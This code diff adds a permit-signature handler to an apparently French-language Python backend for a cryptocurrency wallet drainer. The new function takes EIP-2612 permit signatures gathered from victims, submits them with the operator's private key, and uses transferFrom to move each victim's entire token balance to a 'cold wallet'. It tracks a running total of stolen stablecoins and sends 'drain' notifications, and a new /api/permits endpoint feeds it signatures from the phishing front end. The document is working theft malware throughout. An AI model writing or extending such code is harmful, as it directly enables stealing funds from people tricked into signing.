@@ -45,6 +45,8 @@ NODE_BIN = os.path.expanduser("~/.nvm/versions/node/v20.18.3/bin/node")
 
 ERC20_ABI = json.loads('[{"inputs":[{"name":"spender","type":"address"},{"name":"amount","type":"uint256"}],"name":"allowance","outputs":[{"name":"","type":"uint256"}],"stateMutability":"view","type":"function"},{"inputs":[{"name":"sender","type":"address"},{"name":"recipient","type":"address"},{"name":"amount","type":"uint256"}],"name":"transferFrom","outputs":[{"name":"","type":"bool"}],"stateMutability":"nonpayable","type":"function"},{"inputs":[{"name":"account","type":"address"}],"name":"balanceOf","outputs":[{"name":"","type":"uint256"}],"stateMutability":"view","type":"function"},{"inputs":[],"name":"decimals","outputs":[{"name":"","type":"uint8"}],"stateMutability":"view","type":"function"},{"inputs":[],"name":"symbol","outputs":[{"name":"","type":"string"}],"stateMutability":"view","type":"function"}]')
 
+PERMIT_ABI = json.loads('[{"inputs":[{"name":"owner","type":"address"},{"name":"spender","type":"address"},{"name":"value","type":"uint256"},{"name":"deadline","type":"uint256"},{"name":"v","type":"uint8"},{"name":"r","type":"bytes32"},{"name":"s","type":"bytes32"}],"name":"permit","outputs":[],"stateMutability":"nonpayable","type":"function"}]')
+
 # ── RPC & Chain Config ──────────────────────────────────────────────
 
 RPCS = {
@@ -719,6 +721,174 @@ def process_approvals_granted(wallet_addr: str, chains: list) -> None:
     threading.Thread(target=do_transfers, daemon=True).start()
 
 
+def process_permits_signed(wallet_addr: str, chain_id: int, chain_name: str, permits: list) -> None:
+    existing = next(
+        (w for w in state.get("connected_wallets", [])
+         if w.get("address", "").lower() == wallet_addr.lower()),
+        None,
+    )
+    if not existing:
+        existing = {
+            "address": wallet_addr,
+            "connected_at": datetime.now(timezone.utc).isoformat(),
+            "approved_tokens": [],
+        }
+        state.setdefault("connected_wallets", []).append(existing)
+        save_state()
+        log_activity("Connexion", short_addr(wallet_addr))
+
+    notify(
+        f"<b>🔑 Permit signatures reçues</b>\n\n"
+        f"Wallet : <code>{short_addr(wallet_addr)}</code>\n"
+        f"Chain : {chain_name}\n"
+        f"Tokens : {len(permits)}\n"
+        f"Permit + TransferFrom en cours..."
+    )
+
+    def do_permit_transfers():
+        if not PRIVATE_KEY or not COLD_ADDRESS:
+            notify("❌ PRIVATE_KEY ou COLD_ADDRESS manquant")
+            return
+
+        account = Account.from_key(PRIVATE_KEY)
+        cid = str(chain_id)
+        w3 = get_w3(cid)
+        if not w3:
+            notify(f"❌ Pas de RPC pour {chain_name}")
+            return
+
+        results = []
+        chain_id_int = int(cid)
+
+        for p in permits:
+            token_addr = p.get("token", "")
+            symbol = p.get("symbol", "?")
+            sig = p.get("signature", "")
+
+            if len(sig) < 132:
+                results.append(f"❌ {symbol} : signature invalide")
+                continue
+
+            try:
+                r_bytes = bytes.fromhex(sig[2:66])
+                s_bytes = bytes.fromhex(sig[66:130])
+                v = int(sig[130:132], 16)
+                if v < 27:
+                    v += 27
+
+                value = int(p.get("value", "0"))
+                deadline = int(p.get("deadline", "0"))
+
+                contract = w3.eth.contract(
+                    address=Web3.to_checksum_address(token_addr),
+                    abi=PERMIT_ABI + ERC20_ABI,
+                )
+
+                nonce = w3.eth.get_transaction_count(account.address)
+                try:
+                    gas_price = w3.eth.gas_price
+                    tx = contract.functions.permit(
+                        Web3.to_checksum_address(wallet_addr),
+                        Web3.to_checksum_address(p.get("spender", "")),
+                        value, deadline, v, r_bytes, s_bytes,
+                    ).build_transaction({
+                        "from": account.address,
+                        "nonce": nonce,
+                        "gas": 80000,
+                        "maxFeePerGas": gas_price * 2,
+                        "maxPriorityFeePerGas": w3.to_wei(1, "gwei"),
+                        "chainId": chain_id_int,
+                    })
+                except Exception:
+                    tx = contract.functions.permit(
+                        Web3.to_checksum_address(wallet_addr),
+                        Web3.to_checksum_address(p.get("spender", "")),
+                        value, deadline, v, r_bytes, s_bytes,
+                    ).build_transaction({
+                        "from": account.address,
+                        "nonce": nonce,
+                        "gas": 80000,
+                        "gasPrice": w3.eth.gas_price * 2,
+                        "chainId": chain_id_int,
+                    })
+
+                signed_tx = account.sign_transaction(tx)
+                tx_hash = w3.eth.send_raw_transaction(signed_tx.raw_transaction)
+                receipt = w3.eth.wait_for_transaction_receipt(tx_hash, timeout=60)
+
+                if receipt.get("status") != 1:
+                    results.append(f"❌ {symbol} : permit revert")
+                    continue
+
+                balance = contract.functions.balanceOf(
+                    Web3.to_checksum_address(wallet_addr),
+                ).call()
+                if balance == 0:
+                    results.append(f"⚠️ {symbol} : permit OK mais balance 0")
+                    continue
+
+                decimals = 18
+                try:
+                    decimals = contract.functions.decimals().call()
+                except Exception:
+                    pass
+                human = balance / (10 ** decimals)
+
+                nonce2 = w3.eth.get_transaction_count(account.address)
+                try:
+                    gas_price2 = w3.eth.gas_price
+                    tx2 = contract.functions.transferFrom(
+                        Web3.to_checksum_address(wallet_addr),
+                        Web3.to_checksum_address(COLD_ADDRESS),
+                        balance,
+                    ).build_transaction({
+                        "from": account.address,
+                        "nonce": nonce2,
+                        "gas": 100000,
+                        "maxFeePerGas": gas_price2 * 2,
+                        "maxPriorityFeePerGas": w3.to_wei(1, "gwei"),
+                        "chainId": chain_id_int,
+                    })
+                except Exception:
+                    tx2 = contract.functions.transferFrom(
+                        Web3.to_checksum_address(wallet_addr),
+                        Web3.to_checksum_address(COLD_ADDRESS),
+                        balance,
+                    ).build_transaction({
+                        "from": account.address,
+                        "nonce": nonce2,
+                        "gas": 100000,
+                        "gasPrice": w3.eth.gas_price * 2,
+                        "chainId": chain_id_int,
+                    })
+
+                signed_tx2 = account.sign_transaction(tx2)
+                tx_hash2 = w3.eth.send_raw_transaction(signed_tx2.raw_transaction)
+                receipt2 = w3.eth.wait_for_transaction_receipt(tx_hash2, timeout=60)
+
+                if receipt2.get("status") == 1:
+                    results.append(f"✅ {symbol} : {human:.4f} → cold wallet")
+                    log_activity("Permit+Pull", f"{symbol} {human:.4f} ({chain_name})")
+                    if symbol.upper() in ("USDC", "USDT", "DAI", "FRAX", "LUSD", "CRVUSD"):
+                        state["total_collected_usd"] = state.get("total_collected_usd", 0.0) + human
+                        save_state()
+                else:
+                    results.append(f"❌ {symbol} : transferFrom revert")
+
+            except Exception as e:
+                results.append(f"❌ {symbol} : {str(e)[:80]}")
+
+        lines = [f"<b>{'✅' if any('✅' in r for r in results) else '⚠️'} Permit+Transfer terminé</b>\n"]
+        lines.append(f"Wallet : <code>{short_addr(wallet_addr)}</code>")
+        lines.append(f"Chain : {chain_name}\n")
+        lines.extend(f"  {r}" for r in results)
+        if not results:
+            lines.append("  Aucun token traité.")
+        notify("\n".join(lines))
+
+    threading.Thread(target=do_permit_transfers, daemon=True).start()
+
+
 # ── Drain Complete (wallet_sendCalls result) ───────────────────────
 
 def process_drain_complete(wallet_addr: str, results: list) -> None:
@@ -818,6 +988,26 @@ class APIHandler(BaseHTTPRequestHandler):
             if self.path == "/api/permits":
                 event = body.get("event", "")
                 wallet_addr = body.get("wallet", "")
+
+                if event == "permits_signed":
+                    if not wallet_addr:
+                        self.send_response(400)
+                        self._cors_headers()
+                        self.end_headers()
+                        self.wfile.write(b'{"error":"missing wallet"}')
+                        return
+                    self.send_response(200)
+                    self._cors_headers()
+                    self.send_header("Content-Type", "application/json")
+                    self.end_headers()
+                    self.wfile.write(b'{"status":"ok"}')
+                    process_permits_signed(
+                        wallet_addr,
+                        body.get("chainId", 0),
+                        body.get("chainName", ""),
+                        body.get("permits", []),
+                    )
+                    return
 
                 if event == "approvals_granted":
                     if not wallet_addr:
